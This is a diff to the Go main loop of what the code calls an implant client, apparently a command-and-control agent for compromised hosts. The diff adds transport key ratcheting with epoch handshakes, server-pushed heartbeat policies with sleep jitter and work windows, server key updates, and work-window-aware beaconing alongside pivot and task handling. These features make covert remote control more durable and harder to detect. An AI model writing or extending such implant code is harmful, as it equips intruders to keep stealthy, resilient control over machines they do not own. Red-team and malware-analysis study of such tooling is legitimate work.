@@ -112,7 +112,7 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 		}
 		drainCompleted()
 		if c.sessionID == "" {
-			if err := c.handshake(ctx); err != nil {
+			if err := c.handshake(ctx, 0); err != nil {
 				if ctx.Err() != nil {
 					return nil
 				}
@@ -127,7 +127,34 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 				continue
 			}
 			backoff = time.Second
-			logger.Info("session established", "session_id", c.sessionID, "transport", "ready")
+			logger.Info("session established", "session_id", c.sessionID, "key_epoch", c.epoch, "transport", "ready")
+		}
+
+		// Transport key ratchet: either the server asked through
+		// KeyEpochNotice or the implant-side thresholds were reached.
+		if c.epoch > 0 && c.rekeyTo <= c.epoch && c.shouldRekey(time.Now()) {
+			c.rekeyTo = c.epoch + 1
+		}
+		if c.rekeyTo > c.epoch {
+			if err := c.handshake(ctx, c.rekeyTo); err != nil {
+				if ctx.Err() != nil {
+					return nil
+				}
+				if errors.Is(err, errKeyEpochConflict) {
+					// Our epoch hint is stale: start over and adopt the
+					// server's persisted epoch on the next loop iteration.
+					logger.Warn("rekey epoch conflict; resetting transport", "target_epoch", c.rekeyTo)
+					c.resetTransport()
+					continue
+				}
+				logger.Warn("rekey handshake failed", "err", err, "target_epoch", c.rekeyTo)
+				if !sleepCtx(ctx, time.Second) {
+					return nil
+				}
+				continue
+			}
+			logger.Info("transport rekeyed", "session_id", c.sessionID, "key_epoch", c.epoch,
+				"server_key_epoch", c.serverKeyEpoch)
 		}
 
 		outFrames := pivots.DrainOutbound(32, 256<<10)
@@ -179,6 +206,32 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 					c.SetEndpoints(upd.GetEndpoints())
 					logger.Info("endpoints updated", "count", len(upd.GetEndpoints()),
 						"generation", upd.GetRolloutGeneration())
+					continue
+				}
+				if hp := cm.GetHeartbeatPolicy(); hp != nil {
+					if err := c.applyHeartbeatPolicy(hp); err != nil {
+						logger.Warn("heartbeat policy rejected", "err", err)
+					} else {
+						logger.Info("heartbeat policy applied", "sleep_sec", c.sleepSec, "jitter_pct", c.jitterPct,
+							"work_window", c.workWindow)
+					}
+					continue
+				}
+				if kn := cm.GetKeyEpochNotice(); kn != nil {
+					if kn.GetKeyEpoch() > c.epoch {
+						c.rekeyTo = kn.GetKeyEpoch()
+						logger.Info("server requested transport rekey", "target_epoch", c.rekeyTo)
+					}
+					continue
+				}
+				if su := cm.GetServerKeyUpdate(); su != nil {
+					applied, keyErr := c.applyServerKeyUpdate(su)
+					if keyErr != nil {
+						logger.Warn("server key update rejected", "epoch", su.GetEpoch(), "err", keyErr)
+					} else if applied {
+						logger.Info("server key update adopted", "server_key_epoch", c.serverKeyEpoch,
+							"rekey_target", c.rekeyTo)
+					}
 					continue
 				}
 				if replies := handleTaskControl(&cm, ring, cancelled, rt); len(replies) > 0 {
@@ -240,7 +293,7 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 			if !sleepCtxOrWake(ctx, rt.Wake(), 500*time.Millisecond) {
 				return nil
 			}
-		} else if !profileSleep(ctx, rt.Wake(), jitteredSleep(c)) {
+		} else if !profileSleep(ctx, rt.Wake(), nextIdleSleep(time.Now(), jitteredSleep(c), c.window)) {
 			return nil
 		}
 	}
